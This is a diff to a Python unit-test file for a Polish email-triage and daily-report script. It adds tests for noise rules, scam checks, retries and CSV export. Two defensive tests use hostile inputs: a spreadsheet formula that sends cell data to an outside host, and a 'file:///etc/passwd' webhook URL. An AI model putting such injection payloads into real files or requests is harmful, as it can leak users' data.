@@ -1,5 +1,6 @@
 #!/usr/bin/env python3
 """Unit tests for odsiew.py (HOM-135). Run: python3 deploy/poczta/test_odsiew.py"""
+import csv
 import importlib.util
 import io
 import os
@@ -7,11 +8,9 @@ import tempfile
 import time
 import unittest
 import urllib.error
-import warnings
 from unittest import mock
 
 HERE = os.path.dirname(os.path.abspath(__file__))
-warnings.simplefilter("ignore", ResourceWarning)  # short-lived files in tests
 NOW = time.mktime((2026, 11, 11, 12, 0, 0, 0, 0, -1))
 
 
@@ -27,6 +26,16 @@ def load(tmp, **extra):
     return mod
 
 
+def pisz(path, data, encoding="utf-8"):
+    with (open(path, "wb") if isinstance(data, bytes) else open(path, "w", encoding=encoding)) as f:
+        f.write(data)
+
+
+def czytaj(path):
+    with open(path, encoding="utf-8-sig") as f:
+        return f.read()
+
+
 def odp(kat, akcja=0.1, osz=0.05):
     return {"answers": {"kategoria": {"choice": kat}, "akcja": {"noul": akcja},
                         "oszustwo": {"noul": osz}}}
@@ -37,7 +46,7 @@ class Base(unittest.TestCase):
         self.tmpdir = tempfile.TemporaryDirectory()
         self.tmp = self.tmpdir.name
         self.o = load(self.tmp)
-        open(os.path.join(self.tmp, "klucz"), "w").write("k")
+        pisz(os.path.join(self.tmp, "klucz"), "k")
         self.db = self.o.baza()
         self.n = 0
 
@@ -88,7 +97,7 @@ class Parsing(Base):
         d = os.path.join(self.tmp, "poczta", "wp", "INBOX", "cur")
         os.makedirs(d, exist_ok=True)
         p = os.path.join(d, "zly")
-        open(p, "wb").write(b"\xff\xfe\x00garbage\n\n\xff")
+        pisz(p, b"\xff\xfe\x00garbage\n\n\xff")
         m = self.o.wczytaj_mail(p)
         self.assertEqual(m["adres"], "")
 
@@ -152,10 +161,43 @@ class Pass(Base):
         self.mail(temat="Moja", od="ja@wp.pl", konto="gmail", folder="[Gmail]/Wszystkie")
         self.mail(temat="Reklama", od="news@sklep.pl")
         self.o.zapisz_json(os.path.join(self.o.STAN, "reguly.json"), {"szum": ["sklep.pl"]})
-        decide = mock.Mock(side_effect=AssertionError("Jev must not be asked"))
+        self.mail(temat="Koszty", folder="Koszty")
+        self.mail(temat="Podfolder", folder="Archiwum/Sent Items")
+        asked = []
+
+        def decide(q, state, retries=1):
+            asked.append(state["subject"])
+            return odp("wazne")
         with mock.patch.dict(os.environ, {"POCZTA_WP_LOGIN": "ja@wp.pl"}):
             self.o.przebieg(self.db, NOW, decide)
-        self.assertEqual(self.etykiety(), {"Moja": "wlasna", "Reklama": "szum"})
+        self.assertEqual(self.etykiety(), {"Moja": "wlasna", "Reklama": "szum", "Koszty": "wazne"})
+        self.assertEqual(sorted(set(asked)), ["Koszty", "Moja"])  # listed noise costs nothing
+
+    def test_forged_own_sender_is_still_checked_for_scam(self):
+        self.mail(temat="Mam dostęp do Twojego konta", od="ja@wp.pl")
+        with mock.patch.dict(os.environ, {"POCZTA_WP_LOGIN": "ja@wp.pl"}):
+            self.o.przebieg(self.db, NOW, lambda q, s, retries=1: odp("wazne", 0.9, 0.95))
+        self.assertEqual(list(self.etykiety().values()), ["podejrzane"])
+
+    def test_unparsable_message_does_not_block_newer_mail(self):
+        self.mail(temat="Zepsuta", wiek=7200)
+        self.mail(temat="Dobra", wiek=3600)
+        real = self.o.wczytaj_mail
+
+        def parse(path):
+            if path.endswith("1.M1.host:2,S"):
+                raise RuntimeError("bad mime")
+            return real(path)
+        decide = mock.Mock(return_value=odp("szum"))
+        with mock.patch.object(self.o, "wczytaj_mail", parse):
+            for i in range(self.o.MAX_PROB + 2):
+                out = self.o.przebieg(self.db, NOW + i, decide)
+        self.assertEqual(self.etykiety(), {"(nie do odczytania)": "bez-oceny", "Dobra": "szum"})
+        self.assertEqual(out["nowe"], 0)  # after MAX_PROB attempts the broken file is left alone
+
+    def test_report_hour_is_normalised(self):
+        self.assertEqual([self.o._godzina(x) for x in ("7:00", "07:30", " 9:05 ", "25:00", "x", None)],
+                         ["07:00", "07:30", "09:05", "07:00", "07:00", "07:00"])
 
     def test_jev_error_keeps_mail_for_retry(self):
         self.mail(temat="A")
@@ -241,7 +283,7 @@ class Report(Base):
 
     def test_send_and_daily_schedule(self):
         self.fill()
-        open(os.path.join(self.tmp, "ha.webhook"), "w").write("http://192.168.51.11/api/webhook/abc\n")
+        pisz(os.path.join(self.tmp, "ha.webhook"), "http://192.168.51.11/api/webhook/abc\n")
         sent = []
 
         def post(req, timeout):
@@ -259,7 +301,7 @@ class Report(Base):
         self.assertTrue(os.path.exists(os.path.join(self.o.STAN, "raport.txt")))
 
     def test_failed_send_is_retried_and_hides_the_url(self):
-        open(os.path.join(self.tmp, "ha.webhook"), "w").write("http://192.168.51.11/api/webhook/sekret")
+        pisz(os.path.join(self.tmp, "ha.webhook"), "http://192.168.51.11/api/webhook/sekret")
         at = time.mktime((2026, 11, 12, 8, 0, 0, 0, 0, -1))
         res = self.o.raport_dzienny(self.db, at, mock.Mock(side_effect=urllib.error.URLError("x")))
         self.assertEqual(res["wyslany"], False)
@@ -270,7 +312,7 @@ class Report(Base):
         at = time.mktime((2026, 11, 12, 8, 0, 0, 0, 0, -1))
         self.assertEqual(self.o.raport_dzienny(self.db, at)["blad"], "brak-webhooka")
         self.assertFalse(self.o.czas_na_raport(self.db, at + 600))
-        open(os.path.join(self.tmp, "ha.webhook"), "w").write("file:///etc/passwd")
+        pisz(os.path.join(self.tmp, "ha.webhook"), "file:///etc/passwd")
         self.assertEqual(self.o.wyslij({"title": "t", "message": "m"}), "zły adres webhooka")
 
 
@@ -290,12 +332,20 @@ class StatusAndSample(Base):
         self.o.przebieg(self.db, NOW, lambda q, s, retries=1: odp("szum"))
         path, n = self.o.probka(self.db, 3, NOW)
         self.assertEqual(n, 3)
-        rows = open(path, encoding="utf-8-sig").read().splitlines()
+        rows = czytaj(path).splitlines()
         rows[1] += "wazne"
         rows[2] += "ok"
         rows[3] += "?"
-        open(path, "w", encoding="utf-8-sig").write("\n".join(rows) + "\n")
+        pisz(path, "\n".join(rows) + "\n", encoding="utf-8-sig")
         self.assertEqual(self.o.ocena(path), (2, 1, {("szum", "wazne"): 1}))
+
+    def test_sample_neutralises_spreadsheet_formulas(self):
+        self.mail(temat='=WEBSERVICE("http://x/?"&D2)', od="+48123 <@x.pl>")
+        self.o.przebieg(self.db, NOW, lambda q, s, retries=1: odp("szum"))
+        path, _ = self.o.probka(self.db, 5, NOW)
+        row = list(csv.reader(io.StringIO(czytaj(path)), delimiter=";"))[1]
+        self.assertEqual((row[3][:2], row[4][:2]), ("'+", "'="))
+        self.assertFalse(any(c[:1] in "=+-@" for c in row if c))
 
 
 if __name__ == "__main__":
